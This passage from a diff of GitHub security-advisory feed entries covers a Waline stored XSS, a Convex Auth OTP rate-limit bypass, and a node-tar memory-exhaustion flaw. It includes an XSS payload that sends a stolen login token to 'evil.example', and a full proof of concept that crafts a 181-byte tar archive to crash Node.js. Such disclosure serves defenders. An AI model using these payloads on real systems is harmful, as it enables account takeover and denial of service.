-{ "url": "/any-post", "comment": "hi", "nick": "a", "link": "x\"&gt;&lt;img src=x onerror=fetch('//evil.example/'+JSON.parse(localStorage.WALINE_USER).token)&gt;" }
-</code></pre>
-<ol start="2">
-<li>On any page that embeds the <code>UserList</code> widget, the widget concatenates <code>link</code> straight into <code>root.innerHTML</code> with no escaping, so <code>onerror</code> fires for every visitor with no interaction. The <code>nick</code> field is equally injectable but reaches the widget only when Akismet is disabled, since Akismet filters it by default.</li>
-</ol>
-<p>The default comment list (<code>CommentCard</code>) is not affected; it renders <code>nick</code> through Vue <code>{{ }}</code> and normalizes <code>link</code> through <code>isLinkHttp</code>.</p>
-<h3 id="impact">Impact</h3>
-<p>Arbitrary script in the widget's origin against an anonymous viewer: defacement, redirect, phishing, and CSRF-on-behalf.</p>
-<p>When a logged-in user or administrator views the widget, the injected script can read the waline JWT (kept in same-origin <code>localStorage</code>), escalating to account or administrator takeover.</p>
-<h3 id="suggested-fix">Suggested fix</h3>
-<p>HTML-escape every interpolated user field in both widgets; leave <code>comment.comment</code> as is (already server-sanitized).</p>
-<p>Additionally consider routing <code>url</code>/<code>link</code> through the existing <code>isLinkHttp</code> normalization to also block <code>javascript:</code> schemes in the click-gated <code>href</code>.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/walinejs/waline/security/advisories/GHSA-7w94-hxwm-gg99">https://github.com/walinejs/waline/security/advisories/GHSA-7w94-hxwm-gg99</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-64671">https://nvd.nist.gov/vuln/detail/CVE-2026-64671</a></li>
-<li><a href="https://github.com/walinejs/waline/blob/de428ed040b8dd6bfc8c40d38c5fbe8bd708ce86/packages/client/src/widgets/userList.ts#L106-L133">https://github.com/walinejs/waline/blob/de428ed040b8dd6bfc8c40d38c5fbe8bd708ce86/packages/client/src/widgets/userList.ts#L106-L133</a></li>
-<li><a href="https://github.com/walinejs/waline/blob/main/packages/client/src/widgets/userList.ts">https://github.com/walinejs/waline/blob/main/packages/client/src/widgets/userList.ts</a></li>
-<li><a href="https://github.com/advisories/GHSA-7w94-hxwm-gg99">https://github.com/advisories/GHSA-7w94-hxwm-gg99</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-7w94-hxwm-gg99</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-02T22:34:40.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[@convex-dev/auth] Convex Auth: Sign-in rate limiting bypass allows verification code brute force]]></title>
-        <id>https://github.com/advisories/GHSA-c3rg-jwq9-3233</id>
-        <link href="https://github.com/advisories/GHSA-c3rg-jwq9-3233"/>
-        <updated>2026-12-02T21:14:20.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="impact">Impact</h3>
-<p>Apps using an Email or Phone OTP provider could allow an unauthenticated caller unlimited attempts at guessing a verification code.</p>
-<p>Exposure depends on the length of the code the provider generates. Short numeric codes (fewer than 8 digits) are reachable by brute force within their lifetime; longer ones are much less so.</p>
-<h3 id="patches">Patches</h3>
-<p>Upgrading to v0.0.95 closes the attack vector with no further changes required.</p>
-<h3 id="workarounds">Workarounds</h3>
-<p>If unable to patch, ensuring <code>generateVerificationToken</code> returns a minimum 8 digit code greatly reduces risk.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/get-convex/convex-auth/security/advisories/GHSA-c3rg-jwq9-3233">https://github.com/get-convex/convex-auth/security/advisories/GHSA-c3rg-jwq9-3233</a></li>
-<li><a href="https://github.com/convex/convex-auth/releases/tag/v0.0.95">https://github.com/convex/convex-auth/releases/tag/v0.0.95</a></li>
-<li><a href="https://github.com/advisories/GHSA-c3rg-jwq9-3233">https://github.com/advisories/GHSA-c3rg-jwq9-3233</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-c3rg-jwq9-3233</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-02T21:14:18.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[tar] node-tar PathReservations.getDirs() quadratic memory amplification via unbounded symlink linkpath depth — uncatchable OOM process kill]]></title>
-        <id>https://github.com/advisories/GHSA-xm6h-2993-3ch9</id>
-        <link href="https://github.com/advisories/GHSA-xm6h-2993-3ch9"/>
-        <updated>2026-12-02T18:33:15.000Z</updated>
-        <content type="html"><![CDATA[<h3 id="summary">Summary</h3>
-<p>node-tar's PathReservations.getDirs() materializes every parent-directory prefix of a given path as individual strings — an O(N²) operation. The existing maxDepth guard applies only to entry.path, not to entry.linkpath. A crafted archive with a shallow entry.path and a deeply-nested linkpath bypasses the guard entirely, forcing a catastrophic heap allocation. The resulting V8 OOM is uncatchable — try/catch, Promise .catch(), and process.on('uncaughtException') all fail to intercept it. A 181-byte gzip archive is sufficient to instantly kill any Node.js process attempting extraction.</p>
-<h3 id="details">Details</h3>
-<p>ROOT CAUSE</p>
-<p>node-tar enforces a maxDepth=1024 segment cap on entry.path via its CHECKPATH routine. This guard is entirely absent for entry.linkpath — the target path of a symlink entry. PathReservations.reserve() unconditionally pushes entry.linkpath into its path list without any depth validation.</p>
-<p>getDirs() then materializes every parent-directory prefix of that path as individual JavaScript strings. For a linkpath with N segments this produces N strings of average length N/2, totaling O(N²) memory. A linkpath with 10000 segments causes instant catastrophic heap exhaustion.</p>
-<p>The GNU K (LongLink) extended-header mechanism allows a linkpath up to 1 MiB, roughly 524000 segments, which theoretically yields a ~275 GB memory allocation target.</p>
-<p>AFFECTED CODE</p>
-<p>src/path-reservations.ts — getDirs() function
-src/path-reservations.ts — reserve() function (no depth check before pushing linkpath)
-The CHECKPATH routine in extract handling — only validates entry.path, not entry.linkpath</p>
-<p>ATTACK VECTOR</p>
-<ol>
-<li>Craft a tar archive with a GNU K LongLink record that sets linkpath to N segments deep (a/a/a/.../x)</li>
-<li>Keep entry.path shallow (e.g. "ln") so the maxDepth guard passes</li>
-<li>Compress with gzip — 10000-segment archive compresses to 181 bytes</li>
-<li>Send to any service accepting .tar or .tar.gz uploads</li>
-</ol>
-<p>THE UNCATCHABLE FAILURE MODE</p>
-<p>The OOM occurs during PathReservations processing, before any filesystem syscall. V8 heap exhaustion at this stage cannot be intercepted by any JavaScript error handler. The process aborts with FATAL ERROR: Reached heap limit Allocation failed — JavaScript heap out of memory. No graceful recovery is possible.</p>
-<p>VERIFIED RESULTS (Termux, Node.js v24.18.0, tar 7.5.22)</p>
-<p>N=2000: 114MB heap, extracts normally
-N=5000 (12KB archive): 673MB heap, 3.9 seconds, ~55000x memory amplification
-N=10000 (22KB archive): instant fatal OOM, process aborted
-181-byte kill.tar.gz: identical fatal OOM, process aborted</p>
-<p>Terminal output from N=5000 run:
-{"outcome":"rejected","ms":6372.3,"rssMB":795.3,"heapMB":673.5,"error":"ENOENT: Cannot cd into out1"}</p>
-<p>DISTINCTION FROM PRIOR CVEs</p>
-<p>CVE-2026-73566 (mapHas recursion): required the files option, exploited stack overflow in mapHas. This finding requires no options, targets getDirs, exploits heap exhaustion.
-CVE-2026-23950 (Unicode race): entirely different class.
-CVE-2026-59873 (Gzip Bomb): CWE-770, output size consumes disk. This finding exploits linkpath depth consuming heap memory during validation. A decompression output cap would not mitigate this.</p>
-<p>SUGGESTED FIX</p>
-<p>Extend the existing maxDepth check to cover entry.linkpath in the CHECKPATH routine. Additionally, PathReservations.reserve() should reject any path with an excessive segment count before it enters getDirs().</p>
-<h3 id="proof-of-concept">Proof of concept</h3>
-<p>SETUP</p>
-<pre><code>mkdir node-tar-poc &amp;&amp; cd node-tar-poc
-npm init -y &amp;&amp; npm install tar@7.5.22
-</code></pre>
-<p>STEP 1 — Save craft-deep-linkpath.py</p>
-<pre><code>import sys
-
-BLOCK = 512
-
-def ustar(name, typeflag, size, linkname=b''):
-    h = bytearray(BLOCK)
-    h[0:len(name)] = name
-    h[100:108] = b'0000777\x00'
-    h[124:136] = ('%011o' % size).encode() + b'\x00'
-    h[136:148] = b'00000000000\x00'
-    h[148:156] = b'        '
-    h[156:157] = typeflag
-    h[157:157+len(linkname)] = linkname
-    h[257:263] = b'ustar\x00'
-    h[263:265] = b'00'
-    chksum = sum(h)
-    h[148:156] = ('%06o' % chksum).encode() + b'\x00 '
-    return bytes(h)
-
-def pad(data):
-    if len(data) % BLOCK == 0:
-        return data
-    return data + b'\x00' * (BLOCK - (len(data) % BLOCK))
-
-segments, out = int(sys.argv[1]), sys.argv[2]
-deep_link = (b'a/' * segments) + b'x'
-k_header = ustar(b'././@LongLink', b'K', len(deep_link))
-with open(out, 'wb') as fp:
-    fp.write(k_header)
-    fp.write(pad(deep_link))
-    fp.write(ustar(b'ln', b'2', 0, linkname=b'PLACE'))
-    fp.write(b'\x00' * (BLOCK * 2))
-print('wrote', out)
-</code></pre>
-<p>STEP 2 — Save extract.js</p>
-<pre><code>const tar = require('tar')
-const file = process.argv[2]
-const cwd = process.argv[3]
-const t0 = process.hrtime.bigint()
-
-function report(outcome, extra) {
-  const ms = Number(process.hrtime.bigint() - t0) / 1e6
-  console.log(JSON.stringify({ outcome, ms: +ms.toFixed(1),
-    rssMB: +(process.memoryUsage().rss/1048576).toFixed(1),
-    heapMB: +(process.memoryUsage().heapUsed/1048576).toFixed(1), ...extra }))
-}
-
-tar.x({ file, cwd }).then(
-  () =&gt; { report('ok'); process.exit(0) },
-  er =&gt; { report('rejected', { error: String(er &amp;&amp; er.message).slice(0,80) }); process.exit(0) }
-)
-
-process.on('uncaughtException', er =&gt; {
-  report('uncaughtException', { error: String(er &amp;&amp; er.message).slice(0,80) })
-  process.exit(1)
-})
-</code></pre>
-<p>STEP 3 — Generate archives and run</p>
-<pre><code>python3 craft-deep-linkpath.py 5000 sub.tar
-python3 craft-deep-linkpath.py 10000 kill.tar
-gzip -k -9 kill.tar
-</code></pre>
-<p>Demo 1 — amplification (safe, shows O(N2) memory growth):
-<code>node extract.js sub.tar out1</code></p>
-<p>Demo 2 — fatal OOM:
-<code>node --max-old-space-size=256 extract.js kill.tar out2</code></p>
-<p>Demo 3 — 181-byte gzip kill:
-<code>node --max-old-space-size=256 extract.js kill.tar.gz out3</code></p>
-<p>EXPECTED OUTPUT</p>
-<p>Demo 1: <code>{"outcome":"rejected","rssMB":795,"heapMB":673,"error":"ENOENT..."}</code>
-Demo 2: <code>FATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory — Aborted</code>
-Demo 3: <code>identical fatal abort from 181-byte file</code></p>
-<h3 id="impact">Impact</h3>
-<p>Remote unauthenticated denial of service against any Node.js service accepting .tar or .tar.gz uploads. A 181-byte crafted file kills the entire process with no possibility of graceful recovery — try/catch, Promise rejection handlers, and uncaughtException all fail to intercept the V8 heap exhaustion. node-tar is the extraction engine behind npm install, making the affected surface extremely broad.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/isaacs/node-tar/security/advisories/GHSA-xm6h-2993-3ch9">https://github.com/isaacs/node-tar/security/advisories/GHSA-xm6h-2993-3ch9</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-140230">https://nvd.nist.gov/vuln/detail/CVE-2026-140230</a></li>
-<li><a href="https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2">https://github.com/isaacs/node-tar/commit/73b352e0010d6c99794ea7374800816a46d3bdb2</a></li>
-<li><a href="https://github.com/isaacs/node-tar/releases/tag/v8.0.0">https://github.com/isaacs/node-tar/releases/tag/v8.0.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-xm6h-2993-3ch9">https://github.com/advisories/GHSA-xm6h-2993-3ch9</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-xm6h-2993-3ch9</uri>
-        </author>
-        <category label="severity" term="HIGH"/>
-        <published>2026-12-02T18:33:13.000Z</published>
     </entry>
 </feed>
